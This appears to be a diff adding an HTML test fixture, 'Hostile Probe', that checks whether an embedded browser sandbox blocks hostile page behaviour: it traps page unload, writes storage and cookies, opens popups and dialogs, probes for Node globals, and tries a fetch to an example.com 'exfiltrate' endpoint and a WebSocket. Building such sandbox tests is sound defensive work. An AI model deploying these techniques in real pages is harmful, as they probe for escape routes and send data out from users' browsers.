@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <title>Hostile Probe</title>
+  </head>
+  <body>
+    <h1>Hostile HTML</h1>
+    <script>
+      window.addEventListener("beforeunload", (e) => {
+        e.preventDefault();
+        e.returnValue = "stay";
+      });
+
+      const report = {
+        hasRequire: typeof window.require !== "undefined",
+        hasProcess: typeof window.process !== "undefined",
+        hasMegabrain: typeof window.megabrain !== "undefined",
+        fetchBlocked: false,
+        wsBlocked: false,
+        popupBlocked: false,
+        dialogsSuppressed: false,
+        storageWritten: false,
+      };
+      window.__hostileReport = report;
+
+      try {
+        localStorage.setItem("hostile_secret", "top-secret");
+        document.cookie = "hostile_cookie=1";
+        report.storageWritten = localStorage.getItem("hostile_secret") === "top-secret";
+      } catch {
+        report.storageWritten = false;
+      }
+
+      const popup = window.open("https://example.com/popup");
+      report.popupBlocked = popup === null;
+
+      const alertRet = alert("blocked alert");
+      const confirmRet = confirm("blocked confirm");
+      const promptRet = prompt("blocked prompt");
+      report.dialogsSuppressed = alertRet === undefined && confirmRet === false && promptRet === null;
+
+      fetch("https://example.com/exfiltrate")
+        .then(() => {
+          report.fetchBlocked = false;
+        })
+        .catch(() => {
+          report.fetchBlocked = true;
+        });
+
+      try {
+        const ws = new WebSocket("wss://example.com/ws");
+        ws.onerror = () => {
+          report.wsBlocked = true;
+        };
+      } catch {
+        report.wsBlocked = true;
+      }
+    </script>
+  </body>
+</html>
